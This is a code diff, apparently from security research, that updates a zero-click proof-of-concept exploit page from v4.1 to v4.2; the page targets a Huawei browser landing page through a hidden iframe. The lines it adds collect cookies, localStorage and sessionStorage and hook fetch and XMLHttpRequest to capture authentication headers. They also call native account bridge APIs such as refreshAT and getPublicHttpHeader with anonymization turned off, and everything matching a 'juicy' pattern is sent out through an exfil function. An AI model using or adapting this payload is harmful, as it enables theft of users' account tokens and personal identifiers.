@@ -13,7 +13,7 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 </style>
 </head>
 <body>
-<div id="ver">POC v4.1 单页零click</div>
+<div id="ver">POC v4.2 单页零click</div>
 <div id="st">初始化…</div>
 <!-- 隐藏iframe预热：victim响应预取+renderer孵化（原始100%形态核心） -->
 <iframe src="https://feeds-drcn.cloud.huawei.com.cn/landingpage/latest?docid=10510741022426&to_app=hwbrowser&dy_scenario=topicinside&tn=b4c9d0f693f3ba63af5db762e9a4ca88972e7d76d1f1db230d8df3dffdbe2d67&channel=-1&ctype=news&cpid=666&r=CN&pageType=26&share_to=link" style="width:1px;height:1px;opacity:0.05"></iframe>
@@ -39,7 +39,7 @@ var TARGET = 'https://feeds-drcn.cloud.huawei.com.cn/landingpage/latest?docid=10
 function WIN_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + 'v4.1' + ' ' + location.href };
+  var R = { proof: 'P3@' + 'v4.2' + ' ' + location.href };
   try {
     var prev = localStorage.getItem('p3r');
     if (prev) { R.prev = prev.substring(0, 150); }
@@ -79,7 +79,7 @@ function WIN_PAYLOAD() {
       if (s.length > 60 && JUICY.test(s) && !window.__P3_X) {
         window.__P3_X = 1;
         exfil('x_' + id, line);
-        try { alert('[H-016 P3-EXFIL v4.1] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v4.2] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
       } else {
         R['spy_' + id] = line;
       }
@@ -100,14 +100,72 @@ function WIN_PAYLOAD() {
       };
     }
   } catch (e3) { R.spy = 'hwbr protected, skip'; }
+  /* 阶段2.5：origin数据收集+网络在途钩子（AT/ST真正所在=SDK自身API
+   * 调用携带的认证头；landing注册表内getOaid可用） */
+  function juicyCheck(tag, line) {
+    try {
+      var s = String(line || '');
+      if (s.length > 40 && JUICY.test(s)) {
+        exfil('x_' + tag, s);
+        try { alert('[H-016 P3-EXFIL v4.2] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
+      } else {
+        R[tag] = s.substring(0, 500);
+      }
+    } catch (e) { }
+  }
+  try { juicyCheck('cookie', document.cookie); } catch (e) { }
+  try {
+    var lsd = {};
+    for (var lk = 0; lk < localStorage.length; lk++) {
+      var lkk = localStorage.key(lk);
+      lsd[lkk] = (localStorage.getItem(lkk) || '').substring(0, 300);
+    }
+    juicyCheck('ls', JSON.stringify(lsd));
+  } catch (e) { }
+  try {
+    var ssd = {};
+    for (var sk2 = 0; sk2 < sessionStorage.length; sk2++) {
+      var ssk = sessionStorage.key(sk2);
+      ssd[ssk] = (sessionStorage.getItem(ssk) || '').substring(0, 200);
+    }
+    R.ss = JSON.stringify(ssd).substring(0, 300);
+  } catch (e) { }
+  try {
+    var origFetch = window.fetch;
+    if (origFetch) {
+      window.fetch = function (input, init) {
+        try {
+          var fu = (typeof input === 'string') ? input : (input && input.url);
+          var fh = (init && init.headers) ? JSON.stringify(init.headers) : '';
+          R.fh = ((R.fh ? R.fh + '\n' : '') + String(fu).substring(0, 120) + ' | ' + fh.substring(0, 250)).substring(0, 900);
+          if (fh && JUICY.test(fh)) { exfil('x_fh', String(fu) + ' | ' + fh); }
+        } catch (e) { }
+        return origFetch.apply(this, arguments);
+      };
+    }
+  } catch (e) { }
+  try {
+    var origXHROpen = XMLHttpRequest.prototype.open;
+    XMLHttpRequest.prototype.open = function (m, u) {
+      try { R.xu = ((R.xu ? R.xu + '\n' : '') + m + ' ' + String(u).substring(0, 120)).substring(0, 600); } catch (e) { }
+      return origXHROpen.apply(this, arguments);
+    };
+    var origXHRHeader = XMLHttpRequest.prototype.setRequestHeader;
+    XMLHttpRequest.prototype.setRequestHeader = function (k, v) {
+      try {
+        R.xh = ((R.xh ? R.xh + '\n' : '') + k + ': ' + String(v).substring(0, 150)).substring(0, 900);
+        if (String(v).length > 20 && JUICY.test(k + ': ' + v)) { exfil('x_xh', k + ': ' + v); }
+      } catch (e) { }
+      return origXHRHeader.apply(this, arguments);
+    };
+  } catch (e) { }
   function call(id, svc, act, args) {
     try { window._hwbrNative.invoke(svc, act, id, JSON.stringify(args), -1); }
     catch (e) { R[id] = 'ERR ' + e; }
   }
   call('ui', 'account', 'getUserInfo', []);
   call('rat', 'account', 'refreshAT', []);
-  /* ph参数[false]=anonymization关闭→全量公共头（含X-HW-AT/X-HW-ST）；
-   * 空数组会param.size()<1→c=3 STATUS_JSON_EXCEPTION（v3.13实测） */
+  call('oaid', 'browser', 'getOaid', []);
   call('ph', 'browser', 'getPublicHttpHeader', [false]);
   call('ci', 'browser', 'getClientInfo', []);
   call('pl', 'app', 'getPluginList', []);
@@ -119,12 +177,12 @@ function WIN_PAYLOAD() {
       R.hwbrowser_keys = ks.join(',').substring(0, 400);
     } catch (e7) { R.hwbrowser = 'ERR'; }
   }
-  try { alert('[H-016 P3-WIN v4.1] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
+  try { alert('[H-016 P3-WIN v4.2] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
   setTimeout(function () {
     try {
       var dump = JSON.stringify(R, null, 1).substring(0, 1800);
       try { localStorage.setItem('p3r', dump); } catch (e8) { }
-      alert('[H-016 P3-RESULT v4.1] ' + dump);
+      alert('[H-016 P3-RESULT v4.2] ' + dump);
     } catch (e) { }
   }, 1000);
 }
